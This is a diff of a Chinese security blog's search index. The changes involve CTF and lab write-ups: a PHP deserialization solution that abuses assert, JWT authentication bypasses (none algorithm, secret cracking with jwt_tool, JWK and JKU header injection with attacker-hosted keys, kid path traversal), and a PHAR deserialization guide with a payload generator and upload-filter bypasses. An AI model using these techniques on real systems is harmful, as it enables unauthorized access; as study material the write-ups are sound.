-    <url>/2026/05/16/NPUCTF2020-ReadlezPHP-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E/</url>
-    <content><![CDATA[进入题目，查看网页源码
-发现可疑网址，点击进入
-找到题目代码，是反序列化题目核心代码为：public function __destruct()&#123;        $a = $this-&gt;a;        $b = $this-&gt;b;        echo $b($a);    &#125;
-可以构造变量a—&gt;phpinfo()，变量b—&gt;assert；组合起来后—&gt;assert(phpinfo()),使代码执行phpinfo()assert()函数的功能：
-在 PHP 8 以前的版本（如 5.x），assert() 的参数可以是字符串，并会像 eval() 一样被执行
-
-构造出序列化字符串
-O:8:”HelloPhp”:2:{s:1:”a”;s:9:”phpinfo()”;s:1:”b”;s:6:”assert”;}
-
-get传输使网页执行phpinfo()
-传输之前要把source参数去掉，否则会优先执行highlight_file(FILE);的结果而覆盖phpinfo()的执行结果
-
-ctrl+f搜索flag查找到flag
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>MySQL的配置</title>
     <url>/2026/03/29/MySQL%E7%9A%84%E9%85%8D%E7%BD%AE/</url>
     <content><![CDATA[一.下载从MySQL官网上下载第二个文件（约550MB）
@@ -994,334 +1164,256 @@ ctrl+f搜索flag查找到flag
       </tags>
   </entry>
   <entry>
-    <title>MySQL(3)</title>
-    <url>/2026/04/02/MySQL%E5%91%BD%E4%BB%A4-3/</url>
-    <content><![CDATA[一.用户管理1. 创建用户基本格式create user &#x27;username&#x27;@&#x27;localhost&#x27; identified by &#x27;password&#x27;;#&#x27;username&#x27;表示安创建的用尸的用尸名#&#x27;localhost&#x27;表示用户可以通过连接到MySQL服务器的本地主机,用‘%’表示允许来自任何主机的连接。#&#x27;password&#x27;表示要创建的用户的密码
-2. 删除用户基本格式drop user &#x27;username&#x27;@&#x27;localhost&#x27;;#&#x27;username&#x27;表示要删除的用户名
-3. 赋予用户权限基本格式grant 权限 on 数据库名.表名 to 用户名@主机名# 多个权限之间用逗号隔开# 数据库名和表名用*代替分别代表所有数据库和所有表# all privileges 表示赋予所有权限
-实例GRANT SELECT, INSERT ON database_name.table_name TO &#x27;username&#x27;@&#x27;localhost&#x27;;# 给予用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
-4. 取消用户权限基本格式revoke 权限 on 数据库名.表名 from 用户名@主机名
-实例REVOKE SELECT, INSERT ON database_name.table_name FROM &#x27;username&#x27;@&#x27;localhost&#x27;;# 取消用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
+    <title>PHAR文件结构及其在反序列化漏洞中的利用</title>
+    <url>/2026/05/21/PHAR%E6%96%87%E4%BB%B6%E7%BB%93%E6%9E%84%E5%8F%8A%E5%85%B6%E5%9C%A8%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E6%BC%8F%E6%B4%9E%E4%B8%AD%E7%9A%84%E5%88%A9%E7%94%A8/</url>
+    <content><![CDATA[一、什么是 PHAR 文件PHAR（PHp ARchive）是 PHP 的原生归档格式，类似于 Java 的 JAR 文件。它将多个 PHP 文件打包成一个文件，方便分发和应用。PHP 5.3 之后内置了 PHAR 支持。
+一个典型的 PHAR 文件包含四个部分：
+┌─────────────────────────┐│         Stub            │  ← PHAR 文件头├─────────────────────────┤│       Manifest          │  ← 元数据（含反序列化攻击面）├─────────────────────────┤│     File Contents       │  ← 被归档的文件内容├─────────────────────────┤│       Signature         │  ← 文件签名（可选）└─────────────────────────┘
 
-5. 查看用户权限基本格式show grants for 用户名@主机名
-实例SHOW GRANTS FOR &#x27;username&#x27;@&#x27;localhost&#x27;;# 查看用户名=username的用户的所有权限
-权限列表
+二、PHAR 文件结构详解1. Stub（存根）Stub 是 PHAR 文件的最开头部分，是一个 PHP 代码段，当 Phar 文件被 PHP 直接 include 或作为入口文件执行时运行。Stub 的固定格式如下：
+&lt;?php __HALT_COMPILER(); ?&gt;
 
+关键的是 __HALT_COMPILER(); —— 它是一个 PHP 编译器停止标记，告诉 PHP 解析器停止解析后面的内容。Stub 中还可以包含任意内容，因此可以利用这个特征将 PHAR 文件伪装成其他格式，比如：
+// 伪装成 GIFGIF89a&lt;?php __HALT_COMPILER(); ?&gt;// 伪装成 JPEG\xFF\xD8\xFF\xE0&lt;?php __HALT_COMPILER(); ?&gt;// 伪装成 PDF%PDF-1.4&lt;?php __HALT_COMPILER(); ?&gt;// 前面加空格绕过头部校验&lt;?php __HALT_COMPILER(); ?&gt;
 
-权限
-描述
+PHP 解析 __HALT_COMPILER() 时会跳过该行之后的所有内容，因此 Stub 后面的二进制数据不会被当作 PHP 代码执行。
+Stub 是构造 PHAR 文件的必要部分——没有有效的 Stub，PHP 无法识别该文件为 PHAR 归档。
+2. Manifest（清单）Manifest 是 PHAR 文件的核心元数据区，也是整个漏洞利用的关键所在。它的结构如下：
+┌─────────────────────────────────────┐│  Manifest Length (4 bytes)          │  ← 整个 Manifest 的长度├─────────────────────────────────────┤│  Number of Files (4 bytes)          │  ← 归档内文件数量├─────────────────────────────────────┤│  Version (2 bytes)                  │  ← PHAR 版本号（API version）├─────────────────────────────────────┤│  Global Phar Bitmap (4 bytes)       │  ← 全局标志位├─────────────────────────────────────┤│  Metadata Length (4 bytes)          │  ← Metadata 序列化后的长度├─────────────────────────────────────┤│  Metadata (serialized data)         │  ← ⚠️ 反序列化攻击面！├─────────────────────────────────────┤│  File Entry 1: Filename Length      ││  File Entry 1: Filename             ││  File Entry 1: File Header...       │├─────────────────────────────────────┤│  File Entry 2: ...                  │└─────────────────────────────────────┘
 
+Metadata 字段是关键：当 PHP 通过 phar:// 协议访问 PHAR 文件时，无论使用的是 file_get_contents()、file_exists() 还是 include，PHP 都会自动将 Manifest 中的 Metadata 字段反序列化。
+也就是说，攻击者可以在构建 PHAR 文件时，将一个精心构造的 PHP 对象序列化后写入 Metadata 字段，当目标代码通过 phar:// 协议访问该文件时，这个对象就会被自动反序列化，从而触发 POP 链。
+Metadata 是构造反序列化 PHAR 文件的必要部分——没有 Metadata，就不会有反序列化触发点。
+3. File Contents（文件内容区）存储归档中的实际文件内容，每个文件在 Manifest 中都有对应的 File Entry 描述其文件名、大小、压缩方式、权限等信息。
+至少一个文件是构造 PHAR 文件的必要部分——PHAR 归档必须包含至少一个文件条目，否则 PHP 会将其视为无效归档。
+4. Signature（签名）PHAR 文件的末尾有 8 字节的签名标记：
+signature (可变长度) + format (4 bytes) + magic (4 bytes)
 
-
-all privileges
-赋予所有权限
-
-
-select
-查询
-
-
-insert
-插入
-
-
-update
-更新
-
-
-delete
-删除
-
-
-create
-创建
-
-
-drop
-删除
-
-
-alter
-修改
-
-
-二.数据的约束1. 约束类型
-
-
-约束
-描述
+签名类型（format）：
 
 
 
-not null
-不允许为空
-
-
-unique
-唯一
-
-
-primary key
-主键
-
-
-default（默认值）
-当列为空时，显示默认值
-
-
-2. 在创建表时添加约束基本格式create table 表名 (    列名 数据类型 约束,    列名 数据类型 约束,    ...);
-3. 在表创建后修改约束基本格式alter table 表名 modify 列名 数据类型 约束;
-删除约束基本格式alter table 表名 modify 列名 数据类型;# 不加约束，默认为允许null
+值
+算法
 
 
 
+1
+MD5
+
+
+2
+SHA1
+
+
+3
+SHA256
+
+
+4
+SHA512
+
+
+Magic 固定为 GBMB，即 \x47\x42\x4d\x42。
+需要注意的是，签名并非必须的。Phar::stopBuffering() 时如果不主动设置签名，或者手动构造 PHAR 文件时省略签名部分，PHP 依然可以正常解析。
+三、构造PHAR反序列化文件的必要部分使用 PHP 内置的 Phar 类构造一个用于反序列化漏洞利用的 PHAR 文件，需要四个必要步骤，对应 PHAR 文件的四个核心结构：
+&lt;?php// 确保 phar.readonly = Off（运行: php -d phar.readonly=0 gen.php）$phar = new Phar(&#x27;exploit.phar&#x27;);$phar-&gt;startBuffering();$phar-&gt;addFromString(&#x27;dummy.txt&#x27;, &#x27;&#x27;);          // 必要：至少一个文件$phar-&gt;setMetadata($maliciousPayload);          // 必要：恶意序列化数据$phar-&gt;setStub(&quot;&lt;?php __HALT_COMPILER(); ?&gt;&quot;); // 必要：有效存根$phar-&gt;stopBuffering();?&gt;
+
+各部分在漏洞利用中的作用：
+
+
+
+代码
+对应结构
+为什么必要
+
+
+
+new Phar()
+—
+创建 PHAR 对象，开始构建
+
+
+startBuffering()
+—
+启动缓冲，允许在写入前修改
+
+
+addFromString()
+File Contents
+PHAR 归档必须包含至少一个文件，否则解析失败
+
+
+setMetadata()
+Manifest → Metadata
+核心：将恶意对象序列化后存入 Metadata，触发反序列化的源头
+
+
+setStub()
+Stub
+必须包含 __HALT_COMPILER();，否则 PHP 不识别为 PHAR
+
+
+stopBuffering()
+Signature
+完成写入并生成签名，使文件成为完整有效的 PHAR
+
+
+运行生成命令：
+php -d phar.readonly=0 gen_phar.php
+
+生成后的 exploit.phar 可以根据需要重命名为 exploit.jpg、exploit.gif 等，绕过只检查后缀的上传限制。
+四、PHAR 反序列化漏洞原理核心问题当 PHP 通过 phar:// 协议读取文件时，phar_stream_open() 内部会调用 phar_parse_metadata() 函数，该函数对 Manifest 中的 Metadata 使用 unserialize() 进行反序列化。
+// PHP 内核中的简化逻辑（位于 ext/phar/phar.c）phar_entry_info *phar_get_entry_info(phar_archive_data *phar, ...) &#123;    // ...    phar-&gt;metadata = php_var_unserialize(phar-&gt;metadata);  // ← 自动反序列化    // ...&#125;
+
+这意味着只要有文件操作函数接收 phar:// 协议路径，就会触发 Metadata 的 unserialize()，调用流程图：
+phar://upload/evil.jpg  → phar_stream_open()           // 打开 phar 流    → phar_parse_pharfile()      // 解析 PHAR 文件结构      → phar_parse_metadata()    // 解析 Manifest 中的 Metadata        → php_var_unserialize()  // ← 反序列化 Metadata！          → __wakeup() / __destruct() / ...  // 触发魔术方法            → POP 链执行
+
+触发函数列表以下 PHP 文件操作函数在使用 phar:// 协议时，都会触发反序列化：
+文件存在性检查（常见触发点）：
+
+file_exists() — 最常见的检查函数
+is_file() &#x2F; is_dir() &#x2F; is_link() &#x2F; is_writable() &#x2F; is_readable() &#x2F; is_executable()
+filetype()
+
+文件内容读取：
+
+file_get_contents() — 读取文件内容
+fopen() &#x2F; fread() &#x2F; fgets() 等文件句柄操作
+readfile() — 直接输出文件内容
+file() — 按行读取文件到数组
+parse_ini_file() — 解析 ini 配置文件
+
+文件信息获取：
+
+filesize() &#x2F; filectime() &#x2F; filemtime() &#x2F; fileatime()
+stat() &#x2F; lstat() &#x2F; fstat()
+fileowner() &#x2F; filegroup() &#x2F; fileperms() &#x2F; fileinode()
+
+目录操作：
+
+scandir() &#x2F; opendir() &#x2F; readdir()
+glob()（在某些情况下使用 phar://）
+
+包含与执行：
+
+include &#x2F; include_once &#x2F; require &#x2F; require_once — PHP 语句
+highlight_file() &#x2F; show_source()
+
+写入与删除：
+
+unlink() — 删除文件
+copy() — 复制文件（源路径为目标路径会破坏目标文件）
+rename() — 重命名
+file_put_contents() — 写入内容
+touch() — 修改文件时间
+chmod() &#x2F; chown() &#x2F; chgrp() — 修改权限
+
+图像处理函数（GD 库）：
+
+getimagesize() &#x2F; getimagesizefromstring()
+exif_thumbnail() &#x2F; exif_read_data()
+imageloadfont() &#x2F; imagecreatefromgif() &#x2F; imagecreatefrompng() &#x2F; imagecreatefromjpeg()
+
+其他：
+
+md5_file() &#x2F; sha1_file() &#x2F; hash_file() — 计算文件哈希
+finfo-&gt;file() — 检测文件 MIME 类型
+mime_content_type()
+
+利用条件成功利用 PHAR 反序列化需要满足：
+
+存在文件操作函数调用：目标代码中有以上任意一个函数，且其参数部分可控
+phar:// 协议未被禁用：stream_wrapper 中 phar 可用（默认启用）
+能够上传 PHAR 文件：需要将构造好的 PHAR 文件存入目标服务器（任意目录），或者通过其他方式控制目标文件系统路径
+PHP 版本较旧：PHP 8.0 之后对 phar:// 协议的使用有限制（下面详述）
+
+五、利用场景分析场景一：文件包含 + 文件上传// 存在文件包含$file = $_GET[&#x27;file&#x27;];include($file);  // 可以用 phar:// 触发// 存在文件上传，只检查后缀move_uploaded_file($_FILES[&#x27;file&#x27;][&#x27;tmp_name&#x27;], &#x27;upload/&#x27; . $_FILES[&#x27;file&#x27;][&#x27;name&#x27;]);
+
+上传名为 payload.jpg 的 PHAR 文件后，访问：
+http://target/index.php?file=phar://upload/payload.jpg
+
+触发流程：include(&#39;phar://upload/payload.jpg&#39;) → PHAR 解析 → Metadata 反序列化 → __destruct() 执行。
+场景二：file_exists() 检查// 代码中不存在 unserialize，也没有文件包含if (file_exists($filename)) &#123;  // phar:// 触发反序列化    echo &quot;File found&quot;;&#125;
+
+这种情况下代码看起来人畜无害，但攻击者只需找到任意文件上传点上传 PHAR 文件，通过 file_exists() 等简单函数就能触发反序列化。
+场景三：GD 库图像处理// 图像上传后检查合法性$size = getimagesize($uploaded_file);  // 同时触发 phar 反序列化// 或$im = imagecreatefromjpeg($uploaded_file);
+
+上传构造好的 PHAR&#x2F;JPEG 混合文件即可触发。注意：这里 getimagesize() 既是触发函数，又是绕过目标（文件须符合图片格式），属于典型的双重利用。
+六、绕过技巧总结1. 协议可用性绕过部分 PHP 配置会禁用某些协议，但 phar:// 默认一直可用。在 open_basedir 或 disable_functions 限制下尝试：
+// 其他支持 PHAR 的协议变体phar://compress.zlib://phar://compress.bzip2://phar://php://filter/resource=phar://
+
+2. 签名绕过部分 PHP 版本在解析 PHAR 时，如果文件末尾不符合签名格式，会直接报错。但是对于 phar 内容完全可控 的场景，重新计算签名即可。
+另一种做法是利用 Phar::stopBuffering() 前主动设置签名类型：
+$phar-&gt;setSignatureAlgorithm(Phar::SHA1);
+
+3. 文件上传限制绕过
+
+
+服务端检查
+绕过方法
+
+
+
+只检查后缀
+Stub 中添加图片头即可
+
+
+检查 MIME
+修改 Content-Type: image&#x2F;jpeg
+
+
+getimagesize() 检查
+使用真实图片头 + PHAR 拼接（需精确拼接）
+
+
+exif_imagetype() 检查
+同上，需有效图像头
+
+
+文件内容长度限制
+缩小 PHAR 文件体积（只保留一个空文件）
+
+
+文件名 hash 后不可预测
+仍需找到信息泄露或其他途径获取路径
+
+
+4. PHP 版本限制
+
+
+PHP 版本
+PHAR 反序列化状态
+
+
+
+5.3 - 7.x
+完全可用，默认触发
+
+
+8.0 - 8.3
+仍然可用，部分函数有参数校验增强
+
+
+8.0+ (特定修复)
+unlink() 等写入型函数限制了 phar:// 路径的传入
+
+
+七、总结PHAR 反序列化漏洞的发现改变了 PHP 安全领域对反序列化的认知。在传统的反序列化漏洞中，开发者知道要警惕 unserialize() 函数；而 PHAR 反序列化的威胁在于，它通过 phar:// 协议将反序列化”隐藏”在了 file_exists()、getimagesize() 等看似无害的文件操作函数中。
+核心要点：
+
+PHAR 文件的 Metadata 字段会在 phar:// 协议解析时被自动反序列化
+触发函数极其广泛（文件操作、图像处理、包含加载等多达 60+ 个函数）
+上传接口 + phar:&#x2F;&#x2F; 协议 &#x3D; 反序列化漏洞，即使代码中没有显式的 unserialize()
+Stub 的灵活构造使 PHAR 文件可以伪装成任意格式
+构造 PHAR 文件的四个必要部分：Stub、Metadata（恶意对象）、至少一个文件、有效签名
 
 ]]></content>
       <tags>
-        <tag>MySQL</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>PHP高级用法</title>
-    <url>/2026/04/08/PHP%E9%AB%98%E7%BA%A7%E7%94%A8%E6%B3%95/</url>
-    <content><![CDATA[日期和时间date() 函数
-date() 函数用于格式化日期和时间。
-
-&lt;?phpecho date(&quot;Y/m/d&quot;) . &quot;&lt;br&gt;&quot;;echo date(&quot;Y.m.d&quot;) . &quot;&lt;br&gt;&quot;;echo date(&quot;Y-m-d&quot;);?&gt;
-输出结果2026/04/082026.04.082026-04-08
-
-
-
-format字符
-描述
-返回值例子
-
-
-
-Y
-年，四位数字
-例如：1999 或 2003
-
-
-y
-年，两位数字
-例如：99 或 03
-
-
-m
-月，两位数字
-01-12
-
-
-M
-月，完整名称
-January 到 December
-
-
-d
-月份中的第几天，有前导零的 2 位数字
-01-31
-
-
-j
-月份中的第几天，没有前导零
-1-31
-
-
-D
-星期几，缩写
-Mon - Sun
-
-
-l
-星期几,完整名称
-Monday - Sunday
-
-
-H
-小时，24小时制
-00 - 23
-
-
-h
-小时，12小时制
-00 - 12
-
-
-i
-分钟，两位数字
-00 - 59
-
-
-s
-秒，两位数字
-00 - 59
-
-
-包含include() 函数和 require() 函数
-include() 函数和 require() 函数用于包含其他文件的内容
-
-include 和 require 除了处理错误的方式不同之外，在其他方面都是相同的：
-require 生成一个致命错误（E_COMPILE_ERROR），在错误发生后脚本会停止执行。
-include 生成一个警告（E_WARNING），在错误发生后脚本会继续执行。
-尽量使用 require 向执行流引用关键文件。这有助于提高应用程序的安全性和完整性
-
-使用方法&lt;?phpinclude &quot;file.php&quot;;或require &quot;file.php&quot;;?&gt;
-把文件包含后，可以直接调用文件中的公共变量文件处理打开文件&lt;?php$filehandle = fopen(&quot;filename.txt&quot;, &quot;r&quot;);?&gt;
-文件可以通过以下模式打开
-
-
-模式
-描述
-
-
-
-r
-只读，在文件开头读开始
-
-
-r+
-读写，在文件开头读开始
-
-
-w
-只写，打开并清空文件的内容；如果文件不存在，则创建新文件。
-
-
-w+
-读写，打开并清空文件的内容；如果文件不存在，则创建新文件。
-
-
-a
-追加。打开并向文件末尾进行写内容，如果文件不存在，则创建新文件。
-
-
-a+
-读&#x2F;追加，打开并向文件末尾进行写内容，保持文件指针在文件末尾，保持文件内容
-
-
-x
-只写，创建新文件。如果文件已存在，则返回 FALSE 和一个错误。
-
-
-x+
-读写，创建新文件。如果文件已存在，则返回 FALSE 和一个错误。
-
-
-注意：如果 fopen() 函数无法打开指定文件，则返回 0 (false)。关闭文件&lt;?phpfclose($filehandle);?&gt;
-检测文件末尾feof() 函数用于检测文件是否到达末尾。读取文件内容fgets() 函数用于读取文件的一行。# 读取文件的最后一行&lt;?phpif (!feof($filehandle)) &#123;    echo fgets($filehandle);&#125;?&gt;
-运用两函数逐行读取文件内容?php$file = fopen(&quot;welcome.txt&quot;, &quot;r&quot;) or exit(&quot;无法打开文件!&quot;);// 读取文件每一行，直到文件结尾while(!feof($file))&#123;    echo fgets($file). &quot;&lt;br&gt;&quot;;&#125;fclose($file);?&gt;
-cookiecookie是一种小文本文件，用于存储用户信息，例如用户名、密码等。当同一个用户再次访问网站时，网站可以使用 cookie来识别用户。setcookie() 函数用于设置 cookie。语法&lt;?phpsetcookie(&quot;cookie名&quot;, &quot;cookie值&quot;, time());?&gt;
-实例&lt;?phpsetcookie(&quot;user&quot;, &quot;lah&quot;, time() + (60 * 5));?&gt;
-回收 cookie可用 $_COOKIE 数组来回收 cookie&lt;?php// 输出 cookie 值echo $_COOKIE[&quot;user&quot;];// 查看所有 cookieprint_r($_COOKIE);?&gt;
-可用isset() 函数来检查 cookie 是否设置&lt;?phpif (isset($_COOKIE[&quot;user&quot;]))    echo &quot;欢迎 &quot; . $_COOKIE[&quot;user&quot;] . &quot;!&lt;br&gt;&quot;;else    echo &quot;普通访客!&lt;br&gt;&quot;;?&gt;
-删除 cookie把时间设置为过去的时间（负数）&lt;?phpsetcookie(&quot;user&quot;, &quot;&quot;, time() - (60 * 5));?&gt;
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-
-]]></content>
-      <tags>
-        <tag>PHP</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Bp靶场-JWT漏洞</title>
-    <url>/2026/06/06/Burpsuite%E9%9D%B6%E5%9C%BA-JWT%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86%E6%80%BB%E7%BB%93%E5%8F%8A%E5%A4%8D%E7%8E%B0/</url>
-    <content><![CDATA[一.未验证签名绕过JWT认证靶场地址:实验室：通过未验证签名绕过JWT认证 |网络安全学院
-原理:由于服务器未对jwt签名进行验证,导致任何人生成的jwt都可以通过认证
-靶场复现:准备工具:burpsuite加上jwt editor插件拓展
-目的:伪造用户访问后台/admin,越权删除账户carlos
-1.启动靶场,登录账号密码 wiener:peter,抓取带有自身jwt的数据包进行修改显示401 未授权,需要administrator用户才可以访问/admin
-2.发送到repeater模块,点击Json Web Token直接修改sub的值为administrator
-成功200
-可以来到浏览器替换jwt访问/admin页面点击删除,也可以直接在burpsuit上修改url访问路径/admin/delete?username=carlos删除用户这里我替换好了这里直接删除就好了
-二.通过有缺陷的签名验证实现JWT认证绕过靶场地址:实验：通过有缺陷的签名验证绕过JWT认证 |网络安全学院
-原理:服务器允许签名算法为空,可以将签名算法改成none,从而伪造签名
-复现:1.前面的一系列登录,抓包,操作与上一个一致,只有修改签名使用的算法,改成none即可修改之后由此401变成200,可以重复上一个操作了,将有效jwt复制或者直接接口删除用户
-三.通过弱签名密钥绕过JWT认证靶场地址:实验室：通过弱签名密钥绕过JWT认证 |网络安全学院
-准备工具:jwt_tool工具
-原理:由于签名使用对称加密,并且加密的密钥泄露或者使用的弱密码造成攻击者可以使用该密钥伪造jwt
-复现:
-1.登录,抓包,获取jwt
-2.使用jwt_tool工具进行破解
-字典在题目上给了jwt.secrets.list文件
-python jwt_tool.py &lt;JWT&gt; -C -d jwt.secrets.list
-成功获取了密码
-3.使用jwt.io网站使用密码验证,并且修改验证修改
-将右边的有效jwt复制即可,同上
-四.通过JWK头注入实现JWT认证绕过靶场地址:实验：通过JWK头注入实现JWT认证绕过 |Web Security Academy
-原理:JWK内嵌公钥攻击,就是jwt将公钥放在头部,攻击者通过修改头部控制 JWT 验证所使用的公钥,从而使攻击者变成了签发 JWT 的人.
-JWT header 允许：
-&#123;   &quot;alg&quot;:&quot;RS256&quot;,   &quot;jwk&quot;:&#123;     &quot;kty&quot;:&quot;RSA&quot;,     &quot;n&quot;:&quot;攻击者公钥&quot;,     &quot;e&quot;:&quot;AQAB&quot;   &#125;  &#125;
-
-如果服务器：
-直接使用 header.jwk 验证
-
-攻击者：
-
-用自己私钥签名
-把公钥放 header
-
-服务器验证成功。
-复现:
-1.获取带有自己jwt的/admin包发送到repeater模块,使用jwt editor生成新的rsa key成功生成
-2.在repeater模块,注入自己的rsa公钥
-3.修改用户之后还要点一下sign进行签名
-注意:如果生成过多个key的话,要选择对应的,不要选错了
-4.发送数据,已经变成200,可以访问了,可以直接删除用户了
-五.通过JKU头注入绕过JWT认证靶场地址:实验：通过JKU头注入绕过JWT认证 |网络安全学院
-原理:与上一个类似,上一个是直接使用头部的公钥进行验证,这一个则是头部使用jku字段,加载远程的公钥字段,攻击者只需要搭建一个远程服务器构造特定的返回公钥值,就可以实现绕过认证.
-JWT header 支持字段：
-&#123;  &quot;alg&quot;: &quot;RS256&quot;,  &quot;jku&quot;: &quot;https://attacker.com/jwks.json&quot;,  &quot;kid&quot;: &quot;hack&quot;&#125;
-
-jku &#x3D; JSON Web Key URL含义:指定 JWKS 地址
-JWKS格式:
-&#123;  &quot;keys&quot;:[      &#123;      &quot;kid&quot;:&quot;hack&quot;,      &quot;kty&quot;:&quot;RSA&quot;,      &quot;n&quot;:&quot;攻击者公钥&quot;,      &quot;e&quot;:&quot;AQAB&quot;      &#125;     ]  &#125;
-
-复现:1.同上获取数据包,并且通过jwt editor生成rsa key
-2.复制jwk
-3.去提供的漏洞服务器,构造恶意url
-将刚刚复制的jwk放进以下keys里面,构造有效jwks,并且放到返回中
-&#123;  &quot;keys&quot;:[        ]  &#125;
-
-添加之后
-&#123;  &quot;keys&quot;:[      &#123;        &quot;kty&quot;: &quot;RSA&quot;,        &quot;e&quot;: &quot;AQAB&quot;,        &quot;kid&quot;: &quot;fd9a2045-9d42-4952-919a-93a1e35a56ff&quot;,        &quot;n&quot;: &quot;uKtgYTLgMV3BBvLnLfcn_bSN-tRIbP_1oY7Gu3IxY51hLOSIPKiYeRbiI2fEZBmex6JJ7_YRf9SnQBIc_iyBOXNoZnUUZ5qJzPaI1O2mvmQhnXFHkcuMwneSyxQ1lok1SzeL45AalXwMwANCVqUz83VEziJrNc3fFS0RtoSYzsf3v6uJ82QsMWJ-QTZNhUibvd3BCOIh8aLL-IzFk48fRwcz3CBn0jgtNcx8OG97C6jt04vp0DYhf5ykdLBbzEb9UnM4HKVTrZXdNB2IwYMfPmwfXCoq-5cOLvC7i_mYsPdS6QmQyezTK824nvgKHA-qXO-wysFoQBlVKmJOM3avBQ&quot;    &#125;    ]  &#125;
-
-
-复制恶意url:https://exploit-0a9300cb04f1772a82f3bec4013d000e.exploit-server.net/exploit
-4.回到burpsuite的repeater模块,json web token添加头部字段jku,并且将kid修改成我们刚刚生成的kid,还有administrator
-5.最后sign签名,发包,成功200
-六. 通过kid头路径遍历实现JWT认证绕过靶场地址:实验：通过kid头路径穿越JWT认证 |网络安全学院
-原理:有些代码写成
-key = open(&quot;/keys/&quot; + kid + &quot;.pem&quot;)
-
-通过头部的kid遍历本地的签名文件来作为jwt的签名攻击者可以通过使用../../使服务器读取其他目录的文件,进行签名,然而服务器根目录/dev/null会返回空即可以使用这个来用空来验签,我们用空来签名
-复现:1.一如既往登录将数据包发送到repeater,使用jwt editor 生成symmetric key
-2.将k改成AA==,AA==是空的base64编码
-3.回到repeater模块的json web token,将kid改成../../../../../../../dev/null,跳出到根目录的/dev/null,administrator记得修改
-4.签名jwt,点Sign选择刚刚生成的key,确认
-5.成功200
-]]></content>
-      <tags>
-        <tag>JWT</tag>
+        <tag>反序列化</tag>
+        <tag>PHP安全</tag>
+        <tag>PHAR</tag>
+        <tag>文件上传</tag>
       </tags>
   </entry>
   <entry>
@@ -1598,6 +1690,485 @@ private
       </tags>
   </entry>
   <entry>
+    <title>PHP高级用法</title>
+    <url>/2026/04/08/PHP%E9%AB%98%E7%BA%A7%E7%94%A8%E6%B3%95/</url>
+    <content><![CDATA[日期和时间date() 函数
+date() 函数用于格式化日期和时间。
+
+&lt;?phpecho date(&quot;Y/m/d&quot;) . &quot;&lt;br&gt;&quot;;echo date(&quot;Y.m.d&quot;) . &quot;&lt;br&gt;&quot;;echo date(&quot;Y-m-d&quot;);?&gt;
+输出结果2026/04/082026.04.082026-04-08
+
+
+
+format字符
+描述
+返回值例子
+
+
+
+Y
+年，四位数字
+例如：1999 或 2003
+
+
+y
+年，两位数字
+例如：99 或 03
+
+
+m
+月，两位数字
+01-12
+
+
+M
+月，完整名称
+January 到 December
+
+
+d
+月份中的第几天，有前导零的 2 位数字
+01-31
+
+
+j
+月份中的第几天，没有前导零
+1-31
+
+
+D
+星期几，缩写
+Mon - Sun
+
+
+l
+星期几,完整名称
+Monday - Sunday
+
+
+H
+小时，24小时制
+00 - 23
+
+
+h
+小时，12小时制
+00 - 12
+
+
+i
+分钟，两位数字
+00 - 59
+
+
+s
+秒，两位数字
+00 - 59
+
+
+包含include() 函数和 require() 函数
+include() 函数和 require() 函数用于包含其他文件的内容
+
+include 和 require 除了处理错误的方式不同之外，在其他方面都是相同的：
+require 生成一个致命错误（E_COMPILE_ERROR），在错误发生后脚本会停止执行。
+include 生成一个警告（E_WARNING），在错误发生后脚本会继续执行。
+尽量使用 require 向执行流引用关键文件。这有助于提高应用程序的安全性和完整性
+
+使用方法&lt;?phpinclude &quot;file.php&quot;;或require &quot;file.php&quot;;?&gt;
+把文件包含后，可以直接调用文件中的公共变量文件处理打开文件&lt;?php$filehandle = fopen(&quot;filename.txt&quot;, &quot;r&quot;);?&gt;
+文件可以通过以下模式打开
+
+
+模式
+描述
+
+
+
+r
+只读，在文件开头读开始
+
+
+r+
+读写，在文件开头读开始
+
+
+w
+只写，打开并清空文件的内容；如果文件不存在，则创建新文件。
+
+
+w+
+读写，打开并清空文件的内容；如果文件不存在，则创建新文件。
+
+
+a
+追加。打开并向文件末尾进行写内容，如果文件不存在，则创建新文件。
+
+
+a+
+读&#x2F;追加，打开并向文件末尾进行写内容，保持文件指针在文件末尾，保持文件内容
+
+
+x
+只写，创建新文件。如果文件已存在，则返回 FALSE 和一个错误。
+
+
+x+
+读写，创建新文件。如果文件已存在，则返回 FALSE 和一个错误。
+
+
+注意：如果 fopen() 函数无法打开指定文件，则返回 0 (false)。关闭文件&lt;?phpfclose($filehandle);?&gt;
+检测文件末尾feof() 函数用于检测文件是否到达末尾。读取文件内容fgets() 函数用于读取文件的一行。# 读取文件的最后一行&lt;?phpif (!feof($filehandle)) &#123;    echo fgets($filehandle);&#125;?&gt;
+运用两函数逐行读取文件内容?php$file = fopen(&quot;welcome.txt&quot;, &quot;r&quot;) or exit(&quot;无法打开文件!&quot;);// 读取文件每一行，直到文件结尾while(!feof($file))&#123;    echo fgets($file). &quot;&lt;br&gt;&quot;;&#125;fclose($file);?&gt;
+cookiecookie是一种小文本文件，用于存储用户信息，例如用户名、密码等。当同一个用户再次访问网站时，网站可以使用 cookie来识别用户。setcookie() 函数用于设置 cookie。语法&lt;?phpsetcookie(&quot;cookie名&quot;, &quot;cookie值&quot;, time());?&gt;
+实例&lt;?phpsetcookie(&quot;user&quot;, &quot;lah&quot;, time() + (60 * 5));?&gt;
+回收 cookie可用 $_COOKIE 数组来回收 cookie&lt;?php// 输出 cookie 值echo $_COOKIE[&quot;user&quot;];// 查看所有 cookieprint_r($_COOKIE);?&gt;
+可用isset() 函数来检查 cookie 是否设置&lt;?phpif (isset($_COOKIE[&quot;user&quot;]))    echo &quot;欢迎 &quot; . $_COOKIE[&quot;user&quot;] . &quot;!&lt;br&gt;&quot;;else    echo &quot;普通访客!&lt;br&gt;&quot;;?&gt;
+删除 cookie把时间设置为过去的时间（负数）&lt;?phpsetcookie(&quot;user&quot;, &quot;&quot;, time() - (60 * 5));?&gt;
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+]]></content>
+      <tags>
+        <tag>PHP</tag>
+      </tags>
+  </entry>
+  <entry>
